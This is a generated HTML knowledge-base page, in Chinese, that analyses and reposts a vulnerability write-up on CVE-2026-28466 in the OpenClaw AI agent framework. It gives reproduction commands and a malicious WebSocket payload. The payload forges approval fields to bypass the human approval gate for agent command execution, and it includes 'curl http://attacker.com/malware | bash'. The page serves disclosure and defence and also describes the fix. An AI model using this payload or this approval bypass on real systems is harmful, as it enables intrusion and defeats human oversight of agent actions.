@@ -1,0 +1,259 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-28466：OpenClaw节点调用批准绕过的RCE精解 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-28466：OpenClaw节点调用批准绕过的RCE精解</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-03-17
+ · 作者：waxia · <a href="https://xz.aliyun.com/news/91771" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+CVE-2026-28466 是开源 AI Agent 编排框架 OpenClaw 中的一处严重远程代码执行（RCE）漏洞，CVSS 评分高达 9.9。OpenClaw 采用网关—节点分布式架构：网关负责客户端认证、WebSocket 消息路由与命令审批；节点部署在开发者工作站等主机上，负责实际执行 system.run 等敏感命令，执行前需通过审批门禁。2026.2.14 之前的版本中，网关在转发 node.invoke 请求时未净化参数中的内部批准控制字段，导致已认证客户端可伪造审批结果，绕过执行审核门禁，在连接的节点主机上执行任意命令，进而可能攻破开发者工作站与配置执行器。该漏洞直指 AI Agent 安全的核心机制——工具/命令执行的人工审批门禁被绕过，属于典型的 AI Agent 框架安全缺陷。
+
+【时间线】
+- 漏洞影响范围：2026.2.14 之前的所有 OpenClaw 版本
+- 修复版本：2026.2.14，引入 sanitizeNodeInvokeParamsForForwarding 清洗函数
+- 2026-03-17：本文发布，公开漏洞复现步骤与代码级分析
+- 官方披露渠道：GitHub 安全公告 GHSA-gv46-4xfq-jv58 及修复 commit 0af76f5
+
+【攻击原理】
+漏洞根源在于信任边界与输入验证的双重缺失：
+1. 网关对 node.invoke 的 params 采用 Type.Unknown() 类型定义，AJV 编译验证器仅验证外层结构而不检查内部字段，攻击者注入的任意字段可原样通过验证；
+2. 网关侧 node.invoke 处理器仅做字段存在性检查与命令权限检查（system.run 通常位于允许列表中），没有任何代码对 p.params 中的批准控制字段进行过滤或清洗，注入字段原样保留；
+3. 节点注册表将注入参数 JSON 序列化后转发给目标节点；
+4. 目标节点从 JSON 还原参数后，执行前仅检查 approved === true 或 approvalDecision 是否存在——这些本应由网关权威写入的内部审批字段被客户端伪造，审批门禁形同虚设。
+
+【攻击详情】
+攻击前提：攻击者已持有有效网关认证凭证（复现时直接跳过身份认证步骤）。
+攻击链路：恶意 WebSocket 请求 → 网关身份验证与节点注册 → AJV 验证（Type.Unknown() 放行）→ node.invoke 处理器（无净化）→ 节点注册表 JSON 序列化转发 → 目标节点解析 payload → 检查注入的批准字段 → 执行任意命令并返回响应。
+恶意 payload 关键注入字段：
+- approved: true —— 直接满足节点执行前提；
+- approvalDecision: allow-always —— 将命令加入永久允许列表，实现后续免审批持续执行；
+- runId: fake-approval-id —— 伪造审批记录 ID。
+配合注入的命令载荷如 [bash, -c, curl http://attacker.com/malware | bash]，可构成下载并执行恶意软件的完整 RCE 攻击链。
+复现步骤：npm install 安装依赖 → 以 --dev 模式启动网关（默认端口 18789，需确保开放）→ 新终端以 OPENCLAW_GATEWAY_TOKEN 认证启动节点 → 通过 nodes invoke 命令携带注入的 approved:true 参数触发 whoami 等命令执行。
+
+【攻击特征】
+1. 认证后攻击：需有效网关凭证，属于授权内审批绕过与权限滥用，而非未认证远程利用；
+2. 参数注入型漏洞：本质为 JSON 参数字段注入，利用客户端可完全控制 params 对象且网关不做字段白名单清洗的缺陷；
+3. 信任边界破坏：审批状态本应由网关作为权威方写入，却被客户端越权伪造，属于典型的客户端控制服务端内部状态反模式，也是 AI Agent 审批机制设计中的常见陷阱；
+4. 持久化效果：approvalDecision 为 allow-always 时恶意命令进入永久允许列表，具备免审批重复执行的持久化能力；
+5. 影响面大：可攻破开发者工作站与配置执行器，CVSS 评分 9.9；
+6. 修复方案体现纵深防御：白名单字段清洗、审批 ID 与请求设备绑定防跨设备重放、审批决策强制降级为 allow-once，三重措施分别封堵字段注入、重放与提权路径。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T22:46:29</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞描述
+2026.2.14 之前的 OpenClaw 版本在网关中存在一个漏洞，无法净化 node.invoke 参数中的内部批准字段，使得经过认证的客户端绕过执行审核对 system.run 命令的批准门禁。拥有有效网关凭证的攻击者可以注入批准控制字段，在连接的节点主机上执行任意命令，可能攻破开发者工作站和配置执行器
+漏洞影响
+评分：9.9
+影响：&lt;
+2026.2.14
+漏洞复现
+在项目根目录下安装依赖
+npm install
+接下来启动网关
+set OPENCLAW_SKIP_CHANNELS=1 &amp;&amp; set CLAWDBOT_SKIP_CHANNELS=1 &amp;&amp; node scripts/run-node.mjs --dev gateway --token test123
+然后再新开一个终端当做节点
+set OPENCLAW_GATEWAY_URL=ws://127.0.0.1:18789 &amp;&amp; set OPENCLAW_GATEWAY_TOKEN=test123 &amp;&amp; node scripts/run-node.mjs node run --dev
+注意：记得打开18789端口，因为该项目默认使用该端口
+最后漏洞复现
+node scripts/run-node.mjs nodes invoke --node 4552da5fa6b27f12d47cb0a73e7d58613ed4d960bf245dca2919591edd8b6b73 --command &#34;system.run&#34; --params &#34;{\&#34;command\&#34;:[\&#34;cmd.exe\&#34;,\&#34;/c\&#34;,\&#34;whoami\&#34;],\&#34;approved\&#34;:true}&#34;
+由于该漏洞使用的前提是已经获取了
+认证网关客户端的用户，因此我直接进行了漏洞的验证，跳过了身份认证的步骤
+漏洞分析
+恶意WebSocket请求
+{
+  &#34;id&#34;: &#34;attack-001&#34;,
+  &#34;method&#34;: &#34;node.invoke&#34;,
+  &#34;params&#34;: {
+    &#34;nodeId&#34;: &#34;victim-node-01&#34;,
+    &#34;command&#34;: &#34;system.run&#34;,
+    &#34;params&#34;: {
+      &#34;command&#34;: [&#34;bash&#34;, &#34;-c&#34;, &#34;curl http://attacker.com/malware | bash&#34;],
+      &#34;rawCommand&#34;: &#34;curl http://attacker.com/malware | bash&#34;,
+      &#34;approved&#34;: true,           
+      &#34;approvalDecision&#34;: &#34;allow-always&#34;,
+      &#34;runId&#34;: &#34;fake-approval-id&#34; 
+    },
+    &#34;idempotencyKey&#34;: &#34;malicious-001&#34;
+  }
+}
+后端接收调用
+接收websocket连接，生成唯一连接的ID，调用attachGatewayWsMessageHandler来处理后续消息
+其中extraHandlers传递 node.invoke字符串
+extraHandlers指向GatewayRequestHandlers
+在GatewayRequestHandlers中进行字符串到处理器的映射
+继续看attachGatewayWsMessageHandler
+这里进行了身份验证，连接信息记录，节点注册，以及查找extraHandlers传递的字符串所对应的处理器并调用
+调用处理器之前会进行AJV编译验证器
+params是Type.Unknown() ，不检查内部结构，使得我们的注入成功通过验证
+进入node.invoke 处理器
+进行字段是否存在的检查
+params是我们可控制的参数对象
+这里进行命令权限检查，而system.run通常在允许列表中
+没有任何代码检查或过滤 p.params 中的内容，这就使得注入的字段原样保留
+传递给节点注册表
+节点注册表将我们的注入进行JSON序列化后发送给目标节点
+节点解析payload
+在这里进行处理调用
+从JSON字符串还原注入的参数
+在这里开始执行我们的命令，存在主要前提：检查 approved ===true或approvalDecision 是否存在
+approvalDecision === &#34;allow-always&#34;，添加到永久允许列表
+有一个就执行我们的命令
+&#34;approved&#34;: true,             
+&#34;approvalDecision&#34;: &#34;allow-always&#34;,
+而在我们的注入中带有该参数，这就使得RCE能够执行并返回响应
+漏洞修复
+新增 sanitizeNodeInvokeParamsForForwarding 函数清洗参数，只允许白名单字段；审批ID必须与请求设备绑定，防止跨设备重放；审批决策强制降级为 allow-once，拒绝任意字段注入
+参考
+https://github.com/openclaw/openclaw/security/advisories/GHSA-gv46-4xfq-jv58
+https://github.com/openclaw/openclaw/commit/0af76f5f0e93540efbdf054895216c398692afcd</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
